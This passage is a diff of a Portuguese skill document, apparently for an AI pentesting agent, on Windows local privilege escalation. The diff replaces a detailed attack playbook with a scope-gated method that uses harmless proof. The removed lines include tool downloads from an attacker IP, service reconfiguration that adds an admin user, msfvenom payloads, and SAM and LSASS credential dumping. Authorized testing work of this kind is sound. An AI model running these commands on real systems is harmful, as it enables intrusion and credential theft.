@@ -6,466 +6,151 @@ description: >
   post-exploitation.
 ---
 
-# Privesc Windows Skill
+# Elevação local em Windows
 
-Metodologia de escalonamento **local** de privilégio em Windows: sair de um contexto de usuário
-comum e chegar a `NT AUTHORITY\SYSTEM` ou a um administrador local. O foco é **detectar o vetor
-antes de disparar exploit**: cada classe tem um sinal de enumeração barato que diz se ela existe
-naquele host. Não é dump de payloads — é a ordem de trabalho e os critérios de decisão.
-
-Regra central: **`whoami /priv` e `whoami /groups` primeiro**. Metade dos privescs de Windows em
-CTF caem num privilégio já habilitado no token (`SeImpersonate`, `SeBackup`, `SeDebug`) e você
-perde horas em outro vetor por não ter lido o token no primeiro minuto.
-
----
+Com execução como usuário comum ou conta de serviço num host em escopo, descubra se há caminho até
+administrador local ou `NT AUTHORITY\SYSTEM` e prove-o com um comando inofensivo. Leia o token antes de
+qualquer outra coisa e confirme a pré-condição de cada vetor antes de disparar.
 
 ## Quando usar e quando não usar
 
-**Use** quando já há execução como usuário comum ou conta de serviço em host Windows em escopo e a pergunta é a elevação local até SYSTEM ou administrador local.
-
-**Não use:**
+**Use** quando já há execução de comando em host Windows em escopo e a pergunta é a elevação local.
 
 | Situação | Vai para |
 |---|---|
 | Host Linux | `privesc-linux` |
 | O caminho é de domínio: Kerberos, ACL de AD, ADCS, trusts, DCSync | `active-directory` |
-| Já é SYSTEM/admin e a pergunta é coleta e uso de credenciais, lateral, persistência ou rollback | `post-exploitation` |
-| Rede ou serviço interno inalcançável a partir do atacante | `pivoting-tunneling` |
-| Gerar e entregar o executável, MSI ou DLL de teste, com listener e limpeza | `payload-delivery` |
+| Já é SYSTEM ou administrador e a pergunta é coleta e uso de credenciais, lateral, persistência | `post-exploitation` |
+| Rede ou serviço interno inalcançável a partir da máquina de ataque | `pivoting-tunneling` |
+| Gerar e entregar executável, MSI ou DLL com listener | `payload-delivery` |
 | Escolher CVE por build e patch, com fonte atual | `cve-watch` |
 | Travou fora da elevação local, sem próximo passo | `progression` |
-
----
 
 ## Entrada exigida
 
 | Entrada | Se faltar |
 |---|---|
-| Host em escopo e elevação local permitida em `docs/engagement-contract.md` (em CTF, o regulamento da plataforma) | Pare: preencha o contrato ou volte a `engagement-recon` |
+| `engagements/<id>/contract.md` com o host em escopo e elevação local em "Técnicas permitidas" (em CTF, o regulamento e a máquina) | Pare e volte a `engagement-recon` |
+| `engagements/<id>/log.md` aberto | Abra antes do primeiro comando |
 | Execução de comando no host como usuário comum ou conta de serviço | Sem acesso, a skill não se aplica |
-| Saída de `whoami /priv` e `whoami /groups` | Rode antes de qualquer outra coisa (seção 3.2) |
-| Via de transferência e pasta gravável para as ferramentas (seção 3.3) | Fique na enumeração manual com os nativos |
-| Para vetor que altera serviço, binário, task ou registro: modificação permitida no contrato e rollback anotado | Não altere; registre a precondição confirmada como vetor não disparado |
-| Para kernel exploit: permissão explícita e tolerância a instabilidade do host | Não execute; registre como vetor candidato não testado |
-
----
-
-## 1. Conceitos mínimos
-
-- **Token e privilégios.** Todo processo carrega um access token com uma lista de *privileges*.
-  Alguns valem privesc quase direto quando **habilitados** (aparecem em `whoami /priv` como
-  `Enabled`): `SeImpersonatePrivilege` e `SeAssignPrimaryTokenPrivilege` (impersonar token de
-  SYSTEM → Potato family), `SeBackupPrivilege`/`SeRestorePrivilege` (ler/escrever qualquer arquivo,
-  inclusive as hives SAM/SYSTEM), `SeDebugPrivilege` (abrir qualquer processo → dump de LSASS,
-  roubo de token), `SeTakeOwnershipPrivilege` (assumir dono de objeto), `SeLoadDriverPrivilege`
-  (carregar driver → kernel). Contas de serviço (IIS, MSSQL, `LOCAL SERVICE`, `NETWORK SERVICE`)
-  costumam ter `SeImpersonate` — por isso web/DB → SYSTEM é tão comum.
-- **Integrity levels.** O processo roda num nível de integridade: `Low` < `Medium` < `High` <
-  `System`. Usuário comum interativo roda em `Medium`; admin com UAC ativo roda em `Medium` até
-  elevar para `High`. Cheque com `whoami /groups` (procure `Mandatory Label\...`). Um shell
-  `Medium` de um usuário que é membro de `Administrators` **não é** o mesmo que SYSTEM: falta
-  elevar (seção 4.10).
-- **UAC (User Account Control).** Separa o token do admin em dois: um filtrado (Medium) e um cheio
-  (High). Estar no grupo `Administrators` mas em processo Medium significa que você precisa de um
-  **bypass de UAC** para usar o token cheio — isso é elevação admin→admin, não user→admin.
-- **Serviços.** Serviços do Windows rodam tipicamente como SYSTEM. Se você controla **o binário
-  que o serviço executa**, **o caminho até ele**, ou **a configuração do serviço** (`binPath`),
-  você executa código como SYSTEM. Daí a família de vetores de serviço (4.2–4.4).
-- **admin ≠ SYSTEM.** Administrador local é o alvo suficiente para a maioria dos objetivos (ler
-  SAM, instalar serviço, dumpar LSASS). SYSTEM é o teto. Muitos vetores dão SYSTEM direto; outros
-  dão admin, e de admin você vira SYSTEM trivialmente (serviço, `PsExec -s`, task como SYSTEM).
-
-### 1.1 Mapa rápido: privilégio habilitado → vetor
-
-Quando `whoami /priv` mostra um destes como `Enabled`, você já tem o vetor — não enumere mais nada
-antes de tentá-lo:
-
-| Privilégio | O que entrega | Caminho | Seção |
-|---|---|---|---|
-| `SeImpersonatePrivilege` | Impersonar token de SYSTEM | Potato family | 4.1 |
-| `SeAssignPrimaryTokenPrivilege` | Idem (atribuir token primário) | Potato family | 4.1 |
-| `SeBackupPrivilege` | Ler qualquer arquivo (ignora ACL) | Hives SAM/SYSTEM → secretsdump | 4.7 |
-| `SeRestorePrivilege` | Escrever qualquer arquivo/registro | Sobrescrever serviço/auto-run | 4.7 |
-| `SeDebugPrivilege` | Abrir qualquer processo | Dump de LSASS / roubo de token | 4.7 |
-| `SeTakeOwnershipPrivilege` | Assumir posse de objeto | `takeown`/`icacls` → reconfigurar | 4.7 |
-| `SeLoadDriverPrivilege` | Carregar driver | Driver vulnerável → kernel | 4.11 |
-
-Os demais privilégios (`SeChangeNotify`, `SeShutdown`, `SeUndock`...) são padrão de usuário e não
-elevam. Se nenhum da tabela estiver habilitado, siga para os vetores de configuração (seção 4).
-
----
-
-## 2. Ferramentas essenciais
-
-| Ferramenta | Uso principal |
-|---|---|
-| `whoami /priv`, `whoami /groups`, `whoami /all` | Primeiro comando: privilégios, grupos e integridade do token atual |
-| `winPEASx64.exe` / `winPEASany.exe` | Enumeração automatizada completa (serviços, perms, creds, patches) |
-| `PowerUp.ps1` (PowerSploit) | Checks de privesc em PowerShell: `Invoke-AllChecks` |
-| `SharpUp.exe` (GhostPack) | Versão .NET do PowerUp: `SharpUp.exe audit` |
-| `Seatbelt.exe` (GhostPack) | Coleta de contexto host/usuário: `Seatbelt.exe -group=all` |
-| `PrivescCheck.ps1` | Enumeração PowerShell sem dependências externas |
-| `accesschk.exe` (Sysinternals) | Conferir ACL de serviços, arquivos, diretórios, registro |
-| `sc.exe`, `wmic`, `reg.exe`, `schtasks` | Nativos: consultar e reconfigurar serviços, tasks, registro |
-| `PrintSpoofer` / `GodPotato` / `JuicyPotato` | Abuso de `SeImpersonate` (Potato family) → SYSTEM |
-| Metasploit `local_exploit_suggester` | Sugere kernel/privesc exploits a partir da sessão |
-| `impacket-secretsdump`, `mimikatz` | Pós-coleta de creds (→ `post-exploitation`) |
-
-Transfira binários pela via já aberta (SMB, HTTP com `certutil`/`iwr`, upload do C2). Prefira as
-builds oficiais do PEASS-ng e do GhostPack; não rode binário de origem duvidosa no alvo.
-
-> **Nota de uso.** `accesschk.exe` antigo exige `/accepteula` na primeira execução. winPEAS e
-> PowerUp são barulhentos (tocam muitos arquivos/registro) — em engajamento com monitoração,
-> prefira a enumeração manual direcionada da seção 3.
-
-> **Estado de verificação (2026-11-26).** `conferido` (opções batem com `--help`, sem execução contra alvo) em Kali Rolling: `msfvenom` do Metasploit 6.5.7 (payload `windows/x64/exec`; formatos `exe`, `msi`, `dll`), módulos `post/multi/recon/local_exploit_suggester` e `exploit/windows/local/bypassuac_*`, `impacket-secretsdump` 0.13.1 (`-sam`, `-system`, `LOCAL`), `impacket-smbserver` (`shareName sharePath`), `python3 -m http.server`; por leitura do arquivo, `PowerUp.ps1` do PowerSploit 3.0.0 (`Invoke-AllChecks` é alias de `Invoke-PrivescAudit`; `Get-ModifiableService`, `Get-RegistryAlwaysInstallElevated`). `não instalado` no sistema de conferência: SharpUp, Seatbelt, PrivescCheck, accesschk, Potatos, WES-NG. `não verificado`: todo comando que roda no Windows (`whoami`, `sc`, `wmic`, `reg`, `schtasks`, `accesschk`, `certutil`, `msiexec`, argumentos de winPEAS, Potatos, mimikatz) — sem host Windows na conferência. Em outro sistema ou versão, confira a ajuda (`/?`, `--help`, `Get-Help`) antes de usar.
-
----
-
-## 3. Enumeração: automatizada vs manual
-
-### 3.1 Automatizada (rápida, ampla)
-Rode uma passada ampla logo após o foothold e leia o resumo:
-
-```
-winPEASx64.exe quiet cmd fast        # saída enxuta; "fast" pula checks lentos
-powershell -ep bypass -c "Import-Module .\PowerUp.ps1; Invoke-AllChecks"
-SharpUp.exe audit
-powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended"
-```
-
-winPEAS/PowerUp destacam em cor/categoria os achados de alto valor (serviço gravável, unquoted
-path, AlwaysInstallElevated, creds em registro). Trate o resultado como **lista de candidatos a
-confirmar**, não como verdade final — automatizado dá falso-positivo e falso-negativo.
-
-### 3.2 Manual (confirma e cobre o que o automatizado perdeu)
-O mínimo que você roda à mão, sempre, começando pelo token:
-
-```
-whoami /priv                         # privilégios do token (SeImpersonate, SeBackup, SeDebug...)
-whoami /groups                       # grupos e integrity level
-whoami /all                          # tudo, inclusive SID
-systeminfo                           # build/patch level (insumo do kernel exploit)
-hostname & echo %USERNAME%
-net user & net localgroup administrators
-sc query state= all                  # serviços (estado); sc qc <nome> p/ config de um
-wmic qfe get HotFixID,InstalledOn    # patches aplicados (gap de kernel exploit)
-cmdkey /list                         # credenciais salvas reutilizáveis
-```
+| Saída de `whoami /priv` e `whoami /groups` (ou o que o operador já trouxe) | É o passo 2; saída fornecida entra como está |
+| Para enviar ferramenta ao host: "Persistência e modificações" permite arquivo temporário, e há via de transferência | Fique nos comandos nativos |
+| Para vetor que altera serviço, binário, tarefa, registro ou arquivo: item em "Persistência e modificações", valor original anotado e comando inverso escrito | Não altere; registre "pré-condição presente, não disparada" |
+| Para parar ou reiniciar um serviço: o contrato aceita a interrupção daquele serviço, ou o operador combinou a janela | Não reinicie; a prova fica para o próximo reinício natural ou fica não disparada |
+| Para exploit de CVE: permissão explícita e tolerância a queda do host | Não execute; registre como candidato e passe a escolha a `cve-watch` |
 
-A enumeração manual do token é o filtro mais rentável: se `whoami /priv` mostra `SeImpersonate`
-ou `SeBackup`/`SeDebug` como `Enabled`, vá direto ao vetor correspondente (4.1 / 4.7) antes de
-qualquer outra coisa.
+## Fluxo de decisão
 
-### 3.3 Transferência de ferramentas para o alvo
+1. Confira o contrato. Pedido parcial ("só este serviço", "só o token"): avalie o vetor pedido e use a saída reduzida.
+2. Leia o token: `whoami /priv`, `whoami /groups`. Recurso: [enumeracao.md](enumeracao.md).
+3. Privilégio da tabela "Privilégio no token" habilitado: é o vetor; vá direto a ele. Recurso: [vetores-token.md](vetores-token.md).
+4. Membro de `Administrators` com integridade `Medium`: o caso é UAC (admin para admin), não usuário para admin. Recurso: [vetores-instalador-uac-credenciais.md](vetores-instalador-uac-credenciais.md).
+5. Enumeração manual com comandos nativos: serviços, tarefas, chaves de instalador, autoruns, credenciais guardadas, patches. Recurso: [enumeracao.md](enumeracao.md).
+6. Se enviar ferramenta é permitido e o ambiente não é monitorado de forma que o ruído importe: passada automatizada, lida como lista de candidatos. Recurso: [enumeracao.md](enumeracao.md).
+7. Para cada candidato, confirme a pré-condição com `icacls`, `sc`, `reg query` ou `accesschk` antes de disparar. Ordem: o que não altera o host, depois o que altera com valor original anotado, depois o que exige reiniciar serviço, depois exploit de CVE.
+8. Serviços (caminho sem aspas, configuração gravável, binário gravável), DLL e PATH, tarefas e autoruns. Recurso: [vetores-servicos-tarefas.md](vetores-servicos-tarefas.md).
+9. AlwaysInstallElevated e credenciais no host. Recurso: [vetores-instalador-uac-credenciais.md](vetores-instalador-uac-credenciais.md).
+10. Nada de configuração cedeu e o host está desatualizado: liste build e patches e passe a escolha a `cve-watch`; execute só com o gate. Recurso: [exploits-cve.md](exploits-cve.md).
+11. Prove com `whoami /all` executado pelo vetor, gravado em arquivo de prova. Registre o caminho comando a comando.
+12. Restaure o que alterou, remova o que criou, confira e feche a tabela de alterações.
 
-winPEAS, accesschk e as Potato precisam chegar ao host. Use a via já aberta:
+## Regras e limites
 
-```
-# HTTP (servidor na sua máquina: python3 -m http.server 80)
-certutil -urlcache -split -f http://10.10.14.1/winPEASx64.exe C:\Windows\Temp\wp.exe
-powershell -c "iwr http://10.10.14.1/PrintSpoofer.exe -OutFile C:\Windows\Temp\ps.exe"
+**Prova mínima.** A carga de todo vetor é um comando que grava `whoami /all` num arquivo identificado do engajamento. Não crie usuário, não acrescente conta ao grupo de administradores, não troque senha, não desabilite proteção: nada disso prova mais do que o `whoami`, e tudo isso deixa o host mais fraco enquanto existir.
 
-# SMB (impacket-smbserver share . na sua máquina)
-copy \\10.10.14.1\share\accesschk.exe C:\Windows\Temp\
-```
+Se `post-exploitation` vai precisar do privilégio, entregue o vetor reproduzível.
 
-Prefira `C:\Windows\Temp` ou a pasta gravável do usuário. Para cargas .NET (SharpUp, GodPotato),
-confirme a versão do .NET do alvo; para scripts PowerShell, `-ep bypass` evita a política de
-execução sem tocar na configuração global.
+**Valor original antes de alterar.** `binPath`, binário de serviço, script de tarefa, valor de registro: anote ou copie o original no `log.md` antes de escrever, e restaure logo após a prova, não no fim do engajamento. Substituir sem cópia é ação irreversível.
 
----
+**Reinício de serviço é interrupção.** Vários vetores só disparam quando o serviço reinicia. Parar um serviço de produção afeta quem depende dele, e um serviço com `binPath` trocado não volta sozinho. Sem o gate, a pré-condição conferida é o resultado.
 
-## 4. Vetores — detectar e abusar
+**Ferramenta automática.** winPEAS, PowerUp e semelhantes tocam muitos arquivos e chaves e são detectados. A saída é lista de candidatos; veredito só depois da conferência manual.
 
-Para cada classe: **como detectar** (sinal barato de enumeração) e **como abusar** (método público,
-por nome — sem colar payload inteiro). Trabalhe-os na ordem de custo/probabilidade da seção 6.
+**Fora desta skill.** Extrair hives, despejar LSASS e usar o que sair deles é de `post-exploitation`: aqui, `SeBackupPrivilege` ou `SeDebugPrivilege` se provam pelo acesso (ler um arquivo protegido, abrir um processo de SYSTEM), não pela extração. Credencial achada no host é candidata; testá-la é reúso, de `post-exploitation`.
 
-### 4.1 Token impersonation (SeImpersonate → Potato family)
+**Exploit de CVE.** Pode derrubar o host. Exige build vulnerável confirmada pelo patch instalado, permissão explícita e PoC lido antes. Nunca como primeiro passo.
 
-**Detectar:** `whoami /priv` mostra `SeImpersonatePrivilege` e/ou `SeAssignPrimaryTokenPrivilege`
-como `Enabled`. Típico de contas de serviço (IIS `apppool`, `mssql`, `LOCAL/NETWORK SERVICE`).
+**Quem cria remove.** Ferramentas enviadas, executáveis e DLLs plantados, MSI, arquivos de prova, chaves de registro: tudo na tabela de alterações com o comando inverso, removido e conferido antes de sair.
 
-**Abusar:** a família "Potato" força um serviço SYSTEM a autenticar de volta e rouba o token. Qual
-usar depende da build:
-- **PrintSpoofer** — abusa do spooler (named pipe). Funciona em Windows 10/Server 2016–2019 onde
-  o JuicyPotato já não serve. Uso típico: `PrintSpoofer.exe -i -c cmd` (shell interativo) ou
-  `-c "comando"`.
-- **GodPotato** — mais moderno e abrangente (usa DCOM/RPC); cobre Server 2012–2022 e Win10/11.
-  Uso típico: `GodPotato.exe -cmd "cmd /c whoami"`. É o primeiro a tentar hoje em dia.
-- **JuicyPotato** — clássico, depende de um CLSID e de porta DCOM; **não** funciona a partir de
-  Server 2019/Win10 1809. Útil em alvos mais antigos.
-- **RoguePotato / SharpEfsPotato / PrintNotifyPotato** — variantes para quando o spooler está
-  desabilitado ou a build quebrou a técnica anterior.
+**Item recebido aberto.** Túnel ou sessão que outra skill deixou em pé para este trabalho não se fecha enquanto a skill seguinte precisar dele: troque na linha da tabela o nome da dependente. Se o uso acaba aqui, limpe o host, execute o comando de remoção registrado e confira.
 
-Estratégia prática: tente **GodPotato → PrintSpoofer → (alvo antigo) JuicyPotato**, confirmando com
-`whoami` que o comando rodou como `NT AUTHORITY\SYSTEM`.
+### Vereditos
 
-### 4.2 Unquoted service paths
+| Condição observada | Veredito | Estado no contrato |
+|---|---|---|
+| Ferramenta apontou o vetor; ainda não conferido à mão | Candidato | `suspeita` |
+| Pré-condição conferida, prova em andamento (por exemplo, aguardando o gatilho da tarefa) | Em teste | `em validação` |
+| O arquivo de prova mostra `NT AUTHORITY\SYSTEM`, ou membro de `Administrators` com integridade `High` | Elevação obtida | `confirmada` |
+| Pré-condição conferida (privilégio `Enabled`, ACL gravável, as duas chaves em `1`) e vetor não disparado por gate fechado ou pedido só de avaliação | Presente, não disparada | `inconclusiva`, com o gate que faltou |
+| A conferência manual não confirma (sem escrita real, chave só num hive, serviço que você não pode reiniciar e não reinicia sozinho) | Falso positivo | `descartada`; no caso do reinício, `inconclusiva` |
+| Vetor disparado e não cedeu, com o motivo | Caminho descartado | `descartada` |
+| Token sem privilégio útil, nada gravável, sem credencial, host atualizado | Esgotado | `descartada` |
+| Vetor não avaliado por pedido parcial ou falta de ferramenta | Não avaliado | `inconclusiva`, com o vetor nomeado |
+| Erro de ferramenta, sessão caiu, saída truncada | Sem resposta | `inconclusiva`; repita a leitura |
 
-**Detectar:** serviço cujo `ImagePath` tem espaço **e não está entre aspas**. O Windows tenta
-executar cada prefixo até o primeiro espaço (`C:\Program.exe`, depois `C:\Program Files\App.exe`…).
+Administrador com integridade `Medium` não é elevação obtida: diga "admin filtrado por UAC".
 
-```
-wmic service get name,pathname,startmode | findstr /i "auto" | findstr /i /v "c:\windows\\" | findstr /i /v """
-```
+## Privilégio no token
 
-(Lista serviços auto-start com caminho não entre aspas fora de `C:\Windows`.)
+Só conta o privilégio que aparece no token; `Disabled` em geral pode ser habilitado pelo próprio processo, ausente não.
 
-**Abusar:** se você tem **permissão de escrita** num diretório intermediário do caminho (confirme
-com `accesschk`), plante um executável com o nome do prefixo. Ex.: caminho
-`C:\Program Files\Some App\service.exe` com escrita em `C:\Program Files\` → plante
-`C:\Program Files\Some.exe`. Reinicie o serviço (`sc stop`/`sc start`, ou reboot se tiver direito)
-e ele executa seu binário como SYSTEM. Gere o executável com `msfvenom -p windows/x64/exec
-CMD='...' -f exe` ou um adicionador de usuário local.
+| Privilégio | O que entrega | Prova sem extrair nada |
+|---|---|---|
+| `SeImpersonatePrivilege`, `SeAssignPrimaryTokenPrivilege` | Token de SYSTEM por coerção local de um serviço | `whoami` como SYSTEM |
+| `SeBackupPrivilege` | Leitura de qualquer arquivo | Ler um arquivo que a ACL nega |
+| `SeRestorePrivilege` | Escrita em qualquer arquivo ou chave | Escrita é alteração: gate |
+| `SeDebugPrivilege` | Abrir qualquer processo | Abrir handle de um processo de SYSTEM |
+| `SeTakeOwnershipPrivilege` | Assumir posse de objeto | Altera o dono: gate, anote o original |
+| `SeLoadDriverPrivilege` | Carregar driver | Carregar driver altera o kernel: trate como exploit de CVE |
+| `SeManageVolumePrivilege` | Acesso bruto ao volume | Registre como presente |
 
-### 4.3 Weak service permissions (binPath reconfigurável)
+Conta de serviço (IIS, MSSQL, `LOCAL SERVICE`, `NETWORK SERVICE`) quase sempre tem `SeImpersonate`; por isso shell de aplicação web costuma chegar a SYSTEM.
 
-**Detectar:** seu usuário tem direito `SERVICE_CHANGE_CONFIG` sobre um serviço que roda como SYSTEM.
+O que faz um teste válido parecer negativo:
 
-```
-accesschk.exe -accepteula -uwcqv "Users" *
-accesschk.exe -accepteula -uwcqv "%USERNAME%" *
-```
+- `sc config` exige espaço depois de `binPath=`; sem ele o comando falha sem mensagem útil.
+- AlwaysInstallElevated só vale com a chave em `1` nos dois hives, HKLM e HKCU.
+- Caminho de serviço sem aspas só é explorável se você grava num diretório **anterior** ao espaço e o serviço vai reiniciar.
+- A técnica de token depende da build e de serviços ativos (Spooler, DCOM): falha de uma ferramenta não descarta o privilégio.
+- Shell de 32 bits em sistema de 64 lê outra visão do registro e de `System32`: confira a arquitetura do processo antes de concluir que uma chave não existe.
 
-(`-u` sem erros, `-w` só graváveis, `-c` nome de serviço, `-q` sem banner, `-v` verbose.) PowerUp
-reporta isto como `Modifiable` em `Get-ModifiableService`.
+**Estado de verificação (2026-11-27).** Opções do `msfvenom`, de módulos do Metasploit e do `impacket-smbserver` conferidas na máquina de ataque; nenhum comando que roda no Windows foi verificado, por falta de host na conferência. Detalhe em [ferramentas-e-verificacao.md](ferramentas-e-verificacao.md).
 
-**Abusar:** reaponte o `binPath` do serviço para o comando que você quer e reinicie:
+## Critério de saída
 
-```
-sc config <servico> binPath= "C:\caminho\payload.exe"      # espaço após binPath= é obrigatório
-sc stop <servico> & sc start <servico>
-```
+- **Pedido completo:** elevação provada com `whoami /all` e pré-condição no `log.md`; ou cada classe de vetor (token, serviços, DLL/PATH, tarefas e autoruns, instalador, UAC, credenciais, CVE) tem veredito com evidência.
+- **Pedido parcial:** o vetor pedido tem veredito; os demais ficam "não avaliado", nomeados.
+- **Em qualquer caso:** a tabela de alterações está fechada (restaurado ou removido e conferido, ou pendência com caminho e motivo; túnel ou sessão que a skill seguinte usa segue aberto, com ela nomeada na linha), e todo serviço tocado está no estado em que foi encontrado.
+- Pare antes disso se o host ou um serviço ficar instável, numa condição de parada do contrato, ou quando só restar exploit sem permissão.
 
-Para só criar um admin local: `binPath= "cmd /c net user hacker Pass123! /add && net localgroup
-administrators hacker /add"`. O serviço pode falhar ao "iniciar" mas o comando roda como SYSTEM.
+## Próxima skill
 
-### 4.4 Binário de serviço gravável
-
-**Detectar:** você tem escrita **sobre o próprio .exe** do serviço (não o caminho, o arquivo).
-
-```
-accesschk.exe -accepteula -quvw "C:\Program Files\App\service.exe"
-```
-
-**Abusar:** substitua o binário (faça backup do original), reinicie o serviço, restaure depois.
-Mesmo princípio: executado como a conta do serviço (normalmente SYSTEM).
-
-### 4.5 AlwaysInstallElevated
-
-**Detectar:** as duas chaves abaixo valem `1`. **Precisa das duas** (HKLM e HKCU):
-
-```
-reg query HKLM\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-reg query HKCU\Software\Policies\Microsoft\Windows\Installer /v AlwaysInstallElevated
-```
-
-**Validar em laboratório autorizado:** um MSI de prova pode executar um
-comando benigno no contexto elevado. Registre o artefato criado e remova-o
-depois; não crie usuário administrador para demonstrar a falha:
-
-```
-msfvenom -p windows/x64/exec CMD='cmd /c whoami > C:\Windows\Temp\aie-proof.txt' -f msi -o proof.msi
-msiexec /quiet /qn /i proof.msi
-type C:\Windows\Temp\aie-proof.txt
-del C:\Windows\Temp\aie-proof.txt
-```
-
-PowerUp: `Get-RegistryAlwaysInstallElevated` detecta a condição. Verifique a
-disponibilidade do formato MSI na versão instalada de `msfvenom` antes de gerar.
-
-### 4.6 DLL hijacking / PATH gravável
-
-**Detectar:** (a) um serviço ou aplicação privilegiada carrega uma DLL por nome que não existe no
-diretório esperado, e você pode escrever nesse diretório; ou (b) há um diretório **gravável** cedo
-no `PATH` do sistema:
-
-```
-echo %PATH%            # (cmd)   procure entradas graváveis por Users
-$env:Path -split ';'   # (PowerShell)
-accesschk.exe -accepteula -uwdqs "Users" C:\caminho\do\PATH
-```
-
-**Abusar:** plante uma DLL maliciosa com o nome que o processo procura (ordem de busca do Windows)
-no diretório gravável; quando o serviço reinicia/carrega, sua DLL executa no contexto dele. Gere
-com `msfvenom -f dll`. Confirme a DLL faltante com Process Monitor (`NAME NOT FOUND` em `.dll`)
-quando possível.
-
-### 4.7 SeBackup / SeRestore / SeDebug / SeTakeOwnership
-
-**Detectar:** `whoami /priv` mostra um desses `Enabled`.
-
-**Abusar (por privilégio):**
-- `SeBackupPrivilege` — lê qualquer arquivo ignorando a ACL. Copie as hives e extraia as hashes:
-  `reg save hklm\sam sam.hive` + `reg save hklm\system system.hive` (ou via `robocopy /b`,
-  `diskshadow`), depois `impacket-secretsdump -sam sam.hive -system system.hive LOCAL`. Isso dá a
-  hash do admin local → pass-the-hash (ver `post-exploitation`).
-- `SeRestorePrivilege` — escreve qualquer arquivo/registro → sobrescrever binário de serviço ou
-  chaves de auto-run.
-- `SeDebugPrivilege` — abre qualquer processo → dump de LSASS (`procdump -ma lsass.exe`) ou roubo
-  de token de um processo SYSTEM (mimikatz `token::elevate`, PowerShell `Get-System`).
-- `SeTakeOwnershipPrivilege` — assuma a posse de um arquivo de serviço/registro
-  (`takeown`/`icacls`) e reconfigure.
-
-A coleta e o uso das credenciais extraídas são **pós-exploração**; esta skill só abre a porta.
-
-### 4.8 Scheduled tasks graváveis e autoruns
-
-**Detectar:** tarefas agendadas que rodam como SYSTEM/admin e cujo binário/script você pode
-escrever; ou chaves de auto-run graváveis.
-
-```
-schtasks /query /fo LIST /v | findstr /i "TaskName Run As User"
-accesschk.exe -accepteula -quvw "C:\caminho\do\script\da\task"
-reg query HKLM\Software\Microsoft\Windows\CurrentVersion\Run
-```
-
-**Abusar:** substitua o script/binário que a task executa; aguarde o gatilho (horário/evento) ou
-dispare com `schtasks /run /tn <nome>` se tiver direito. Executa no contexto da task.
-
-### 4.9 Credenciais no host (registro, autologon, arquivos)
-
-**Detectar e abusar** (método público; o uso fica em `post-exploitation`):
-- **Autologon** em claro no registro:
-  `reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon"` → `DefaultUserName` /
-  `DefaultPassword`.
-- **Senhas espalhadas** no registro: `reg query HKLM /f password /t REG_SZ /s` (e HKCU).
-- **Credenciais salvas** reutilizáveis: `cmdkey /list` → `runas /savecred /user:ADMIN "comando"`.
-- **Arquivos de instalação/unattended**: `C:\Windows\Panther\Unattend.xml`, `sysprep.inf`,
-  `sysprep.xml`, `web.config`, `.config`, histórico do PowerShell
-  (`ConsoleHost_history.txt`). winPEAS varre esses caminhos automaticamente.
-- **SAM/LSASS** (hashes): mencionado em 4.7 e aprofundado em pós-exploração.
-
-### 4.10 UAC bypass (admin → admin, Medium → High)
-
-**Quando se aplica:** você já é membro de `Administrators`, mas seu processo está em integridade
-`Medium` (confirme com `whoami /groups`). Não é user→admin; é destravar o token cheio.
-
-**Detectar:** `whoami /groups` mostra o grupo `Administrators`, e `whoami /priv` está "pobre"
-(sem `SeDebug` etc. habilitados) — sinal de token filtrado pelo UAC.
-
-**Abusar (conceito, técnica conhecida):** famílias de bypass abusam de binários auto-elevados da
-Microsoft (`fodhelper.exe`, `computerdefaults.exe`, `eventvwr.exe`, `sdclt.exe`) que leem um
-registro gravável pelo usuário e executam o que estiver lá. O conjunto de referência é o
-**UACME** (hfiref0x) — consulte a técnica adequada à build. Metasploit traz módulos
-`exploit/windows/local/bypassuac_*`. Depois do bypass você tem um processo `High` com token cheio.
-
-### 4.11 Kernel exploits (último recurso)
-
-**Quando considerar:** nenhum vetor de configuração acima existe, **e** `systeminfo`/`wmic qfe`
-mostram um host desatualizado (gap de patch). Kernel exploit é instável — pode derrubar o alvo —
-então é o **último** da fila, não o primeiro.
-
-**Detectar:** rode o sugeridor a partir da sessão:
-
-```
-# Metasploit, com uma sessão (meterpreter) aberta:
-use post/multi/recon/local_exploit_suggester
-set SESSION <id>
-run
-```
-
-Fora do Metasploit, cruze `systeminfo` com um comparador de patches público (ex.: Watson/
-WES-NG alimentado pela lista de hotfixes) para listar CVEs candidatas.
-
-**Abusar:** use a PoC pública da CVE sugerida compatível com a build/arquitetura exata. CTFs
-clássicos caem em famílias como MS16-032, MS15-051, PrintNightmare e afins — confirme a build antes
-de disparar. Prefira exploit de configuração sempre que existir; kernel só quando o resto esgotou.
-
----
-
-## 5. Critérios de veredito
-
-- **Vetor confirmado:** a enumeração provou a **precondição** do vetor (privilégio `Enabled`, ACL
-  gravável confirmada por `accesschk`, as duas chaves de AlwaysInstallElevated em `1`, etc.) — não
-  "o winPEAS pintou de vermelho", e sim o sinal verificado à mão.
-- **Privesc alcançado:** você executou um comando e `whoami` retornou `NT AUTHORITY\SYSTEM` **ou**
-  um membro de `Administrators` em processo `High`. Capture a prova (`whoami /all`).
-- **Falso-positivo:** o automatizado apontou o vetor mas a precondição não se confirma (sem escrita
-  real, serviço não reinicia, chave só num hive). Descarte com evidência e siga.
-- **Esgotado (raro):** token sem privilégio útil, nenhum serviço/task/registro gravável, sem
-  AlwaysInstallElevated, sem creds no host, host totalmente corrigido. Só então kernel exploit; se
-  nem isso, reabra a enumeração de credenciais e pivot (`post-exploitation`,
-  `progression`).
-
----
-
-## 6. Fluxo resumido
-
-1. **Token primeiro:** `whoami /priv` + `whoami /groups` + `whoami /all`. Privilégio útil
-   habilitado? → vá direto ao vetor (4.1 SeImpersonate, 4.7 SeBackup/SeDebug).
-2. Já é membro de `Administrators` em Medium? → é UAC bypass (4.10), não user→admin.
-3. Passada automatizada ampla (winPEAS/PowerUp/SharpUp) + manual mínima (seção 3.2).
-4. Trabalhe os vetores de **configuração** por custo/probabilidade:
-   serviços (4.2–4.4) → AlwaysInstallElevated (4.5) → scheduled tasks/autoruns (4.8) →
-   DLL/PATH (4.6) → credenciais no host (4.9).
-5. Cada candidato: **confirme a precondição** com `accesschk`/`reg query` antes de disparar.
-6. Nada de configuração cedeu? Kernel exploit (4.11) com `local_exploit_suggester`, por último.
-7. Alcançou SYSTEM/admin? Prove com `whoami /all` e passe a bola para pós-exploração.
-
----
-
-## 7. Armadilhas e erros comuns
-
-- **Não ler `whoami /priv` primeiro.** É o erro número um. `SeImpersonate`/`SeBackup`/`SeDebug`
